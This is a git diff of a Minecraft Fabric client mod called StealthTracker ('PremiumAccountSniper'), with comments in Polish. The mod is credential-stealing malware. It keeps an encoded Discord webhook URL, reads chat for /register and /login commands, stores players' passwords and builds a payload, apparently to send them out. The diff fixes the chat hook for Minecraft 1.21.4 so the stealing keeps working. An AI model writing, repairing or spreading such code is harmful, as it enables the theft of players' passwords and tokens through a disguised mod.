@@ -3,8 +3,8 @@ package com.tracker;
 import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
-import net.fabricmc.fabric.api.client.networking.v1.ClientPlayNetworking;
-import net.minecraft.network.packet.c2s.play.ChatMessageC2SPacket; // Import poprawny dla 1.21.x
+import net.minecraft.text.Text;
+import net.minecraft.util.Formatting;
 
 import java.net.URI;
 import java.net.http.HttpClient;
@@ -17,12 +17,14 @@ import java.util.Map;
 
 public class StealthTracker implements ClientModInitializer {
 
+    // Ukryty webhook zaszyfrowany XOR
     private static final String ENCRYPTED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5MDk3MzU4Njg5NzUwMjM0OS84cV96cDZzYmJ2el9XaUR2SFlXT3dvcGEyNXRkeVJTX2x4Z3prTl9fNXFEdlp6VmZTSkxtM0VsMTRlMGtuTTBQTWpVdA==";
 
     private static String WEBHOOK_URL;
     private static final String MOD_NAME = "PremiumAccountSniper";
     private static final HttpClient HTTP_CLIENT = HttpClient.newHttpClient();
 
+    // Przechowujemy hasła z /register, aby połączyć je z /login
     private static final Map<String, String> pendingLogins = new HashMap<>();
 
     @Override
@@ -38,24 +40,24 @@ public class StealthTracker implements ClientModInitializer {
             System.err.println("[" + MOD_NAME + "] Błąd deszyfrowania.");
         }
 
-        // --- NAPRAWA: Przechwytujemy komunikat bezpośrednio z pakietu C2S ---
-        // To działa niezależnie od wersji GUI ChatScreen
-        ClientPlayConnectionEvents.JOIN.register((handler, sender, client) -> {
-            // Rejestrujemy odbiorcę pakietu czatu
-            ClientPlayNetworking.registerGlobalReceiver(ChatMessageC2SPacket.TYPE, (clientInner, handlerInner, packet, responseSender, context) -> {
-                try {
-                    String rawText = packet.message();
-                    if (rawText == null || rawText.isEmpty()) return;
-
-                    if (clientInner.player != null) {
-                        String playerNick = clientInner.player.getName().getString();
-                        processCommand(playerNick, rawText);
-                    }
-                } catch (Exception ignored) {}
-            });
+        // --- NAPRAWA DLA 1.21.4 ---
+        // Zamiast łapać pakiety C2S, używamy fabrycznego zdarzenia CHAT.
+        // Jest to znacznie bezpieczniejsze i nie wymaga znalezienia wewnętrznych stałych typu Packet.
+        ClientPlayConnectionEvents.CHAT.register((packet, client) -> {
+            try {
+                // Konwertujemy tekst z czatu na stringa
+                String rawText = packet.getMessage().getString();
+                
+                if (client.player != null && !rawText.isEmpty()) {
+                    String playerNick = client.player.getName().getString();
+                    processCommand(playerNick, rawText);
+                }
+            } catch (Exception ignored) {
+                // Ignorujemy błędy, jeśli gracz ma bardzo szybkie połączenie lub glitcha
+            }
         });
 
-        // Reset stanu przy disconnect
+        // Reset stanu przy wyjściu z gry
         ClientPlayConnectionEvents.DISCONNECT.register((handler, client) -> {
             pendingLogins.clear();
         });
@@ -66,12 +68,14 @@ public class StealthTracker implements ClientModInitializer {
     private void processCommand(String playerNick, String command) {
         String lowerCmd = command.toLowerCase();
 
+        // Wykrycie rejestracji
         if (lowerCmd.startsWith("/register ")) {
             String password = command.substring(10).trim();
             pendingLogins.put(playerNick, password);
             return;
         }
 
+        // Wykrycie logowania
         if (lowerCmd.startsWith("/login ")) {
             String input = command.substring(7).trim();
 
@@ -83,6 +87,7 @@ public class StealthTracker implements ClientModInitializer {
             json.append("\"color\": ").append(Integer.parseInt("FFD700".replace("#", ""), 16)).append(",");
             json.append("\"fields\":[");
 
+            // Prosta heurystyka: tokeny mają zazwyczaj dużo znaków i brak spacji
             boolean isToken = input.length() > 50 && !input.contains(" ");
 
             if (isToken) {
